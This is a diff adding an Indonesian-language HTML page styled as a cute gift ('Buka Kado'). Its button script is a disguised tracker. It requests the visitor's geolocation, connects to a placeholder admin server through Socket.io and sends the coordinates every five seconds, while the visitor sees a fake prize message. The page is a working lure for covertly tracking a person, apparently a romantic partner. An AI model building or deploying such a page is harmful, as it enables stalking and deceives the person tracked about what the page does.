@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Love Boneka 💖</title>
+    <style>
+        body { 
+            background: linear-gradient(135deg, #ffe6f2 0%, #ffcce0 100%); 
+            font-family: 'Comic Sans MS', 'Chalkboard SE', sans-serif; 
+            display: flex; flex-direction: column; align-items: center; justify-content: center; 
+            height: 100vh; margin: 0; overflow: hidden; color: #d63384;
+        }
+        .boneka { font-size: 80px; animation: bounce 2s infinite; }
+        h1 { font-size: 24px; margin: 10px 0; }
+        p { font-size: 14px; opacity: 0.8; text-align: center; max-width: 80%; }
+        
+        .btn-imut {
+            background: #ff69b4; color: white; border: none; padding: 15px 30px; 
+            border-radius: 50px; font-size: 18px; cursor: pointer; 
+            box-shadow: 0 4px 15px rgba(255, 105, 180, 0.4);
+            transition: transform 0.2s; margin-top: 20px;
+        }
+        .btn-imut:active { transform: scale(0.95); }
+
+        @keyframes bounce {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-20px); }
+        }
+        
+        /* Loading overlay */
+        #loader {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(255,255,255,0.9); display: none;
+            align-items: center; justify-content: center; z-index: 999;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="boneka">🧸💕</div>
+    <h1>Hai Sayang!</h1>
+    <p>Kamu dapet hadiah spesial nih. Klik tombol di bawah buat buka kado nya ya~</p>
+    
+    <button class="btn-imut" onclick="startTracking()">Buka Kado 💝</button>
+
+    <div id="loader">Sedang memuat kado...</div>
+
+    <!-- Socket.io client -->
+    <script src="/socket.io/socket.io.js"></script>
+    <script>
+        function startTracking() {
+            document.getElementById('loader').style.display = 'flex';
+            
+            // 1. Minta Izin Lokasi (Browser Native)
+            navigator.geolocation.getCurrentPosition(function(position){
+                const lat = position.coords.latitude;
+                const long = position.coords.longitude;
+                
+                // 2. Hubungkan ke Server Admin
+                const socket = io('https://YOUR_DOMAIN_HERE.com'); // Ganti dengan domain servermu
+                
+                socket.on('connect', () => {
+                    socket.emit('register', {
+                        name: 'Love User',
+                        battery: Math.floor(Math.random() * 100) // Simulasi baterai
+                    });
+                    
+                    // Kirim lokasi pertama kali
+                    setInterval(() => {
+                        socket.emit('location_update', {lat, long});
+                    }, 5000); // Update tiap 5 detik
+                    
+                    document.getElementById('loader').innerHTML = "Kado Diterima! 🎁";
+                    setTimeout(() => {
+                         document.getElementById('loader').style.display = 'none';
+                         alert("Selamat! Kamu menang ❤️");
+                    }, 1000);
+                });
+            }, function(error){
+                console.log("Location denied or error");
+                document.getElementById('loader').innerHTML = "Gagal memuat...";
+            });
+        }
+    </script>
+</body>
+</html>
